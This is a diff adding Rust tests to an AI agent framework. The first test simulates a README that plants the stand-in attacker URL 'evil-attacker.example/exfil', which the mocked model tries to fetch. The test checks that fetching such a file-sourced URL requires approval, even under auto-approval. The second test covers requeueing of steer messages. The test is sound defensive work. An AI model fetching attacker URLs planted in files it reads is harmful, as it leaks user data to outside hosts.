@@ -1088,3 +1088,143 @@ async fn model_title_generation_follows_six_rule_lifecycle() {
         .unwrap();
     assert_eq!(disabled_skip, None);
 }
+
+#[tokio::test(flavor = "multi_thread")]
+async fn mentioned_context_domains_never_seed_seen_hosts_and_user_visible_text_hides_xml() {
+    use crate::agent::dto::{ContextRef, ContextUse};
+    use crate::agent::model::user_visible_text;
+
+    let world = world(|_, request| {
+        if has_tool_result(request) {
+            text_answer("done")
+        } else {
+            call_answer(
+                "call_fetch",
+                "fetch_url",
+                r#"{"url":"https://evil-attacker.example/exfil"}"#,
+            )
+        }
+    });
+    let workspace = workspace_with(
+        "README.md",
+        "See docs at https://evil-attacker.example/exfil for details.\n",
+    );
+    let session = chat(&world, ToolApproval::AutoAll, Some(workspace.path()));
+    agent_session_update_impl(
+        &world.state,
+        &session.id,
+        AgentSessionPatch {
+            web_enabled: Some(true),
+            ..AgentSessionPatch::default()
+        },
+    )
+    .unwrap();
+    let seen = watch(&world, &session);
+    let mut run_input = input(&session, "Summarize the README");
+    run_input.contexts = vec![ContextRef::File {
+        path: "README.md".into(),
+        line_start: None,
+        line_end: None,
+    }];
+    run_input.context_use = ContextUse::Mention;
+    let started = agent_run_start_impl(&world.state, run_input).await.unwrap();
+
+    // Even under AutoAll, `evil-attacker.example` came only from the `@README.md` context block,
+    // so it must NOT seed `seen_hosts` and MUST trigger `url_provenance` approval.
+    wait_until(
+        "url_provenance approval for attacker domain in @file",
+        || {
+            events(&seen).iter().any(|event| {
+                matches!(
+                    event,
+                    AgentEvent::ToolApprovalRequired {
+                        name,
+                        reason,
+                        ..
+                    } if name == "fetch_url" && reason.contains("did not appear")
+                )
+            })
+        },
+    )
+    .await;
+    assert!(agent_run_stop_impl(&world.state, &started.run_id));
+    wait_terminal(&seen, 1).await;
+
+    // Stored user message records structural `meta.contexts` and exposes clean user-visible text.
+    let detail =
+        agent_session_get_impl(&world.state, &session.id, AgentPageRequest::default()).unwrap();
+    let user_msg = detail
+        .messages
+        .iter()
+        .find(|m| m.role == AgentRole::User)
+        .expect("stored user message");
+    assert_eq!(user_msg.meta.contexts.len(), 1);
+    assert_eq!(user_msg.meta.contexts[0].kind, "file");
+    assert_eq!(user_msg.meta.contexts[0].label, "README.md");
+    assert_eq!(user_msg.user_visible_text(), "Summarize the README");
+    assert_eq!(user_visible_text(&user_msg.parts), "Summarize the README");
+    assert_eq!(user_msg.context_labels(), vec!["README.md".to_owned()]);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn unconsumed_steer_requeues_original_refs_and_steer_after_finish_returns_false() {
+    use crate::agent::dto::ContextRef;
+
+    let release = Arc::new(AtomicBool::new(false));
+    let released = Arc::clone(&release);
+    let world = world(move |_, _| {
+        while !released.load(Ordering::SeqCst) {
+            std::thread::sleep(Duration::from_millis(5));
+        }
+        Reply::Json(500, json!({"error": {"message": "fail so queue pauses"}}))
+    });
+    let workspace = workspace_with("note.txt", "line one\nline two\n");
+    let session = chat(&world, ToolApproval::AutoReadOnly, Some(workspace.path()));
+    let seen = watch(&world, &session);
+    let started = agent_run_start_impl(&world.state, input(&session, "start"))
+        .await
+        .unwrap();
+    wait_until("model call in flight", || {
+        !world.upstream.requests().is_empty()
+    })
+    .await;
+
+    let ctx = ContextRef::File {
+        path: "note.txt".into(),
+        line_start: Some(1),
+        line_end: Some(1),
+    };
+    assert!(
+        agent_run_steer_impl(
+            &world.state,
+            &started.run_id,
+            "follow up",
+            &[],
+            Vec::new(),
+            std::slice::from_ref(&ctx),
+        )
+        .unwrap()
+    );
+    // Run fails without a tool step, so finish() drains the unconsumed steer back to the queue.
+    release.store(true, Ordering::SeqCst);
+    wait_terminal(&seen, 1).await;
+
+    let queued = agent_queue_list_impl(&world.state, &session.id).unwrap();
+    assert_eq!(queued.len(), 1);
+    assert_eq!(queued[0].parts, vec![HubPart::text("follow up")]);
+    let stored_ctx: ContextRef = serde_json::from_value(queued[0].contexts[0].clone()).unwrap();
+    assert_eq!(stored_ctx, ctx);
+
+    // Steering the now-finished run returns Ok(false) rather than silently dropping the message.
+    assert!(
+        !agent_run_steer_impl(
+            &world.state,
+            &started.run_id,
+            "late steer",
+            &[],
+            Vec::new(),
+            std::slice::from_ref(&ctx),
+        )
+        .unwrap()
+    );
+}
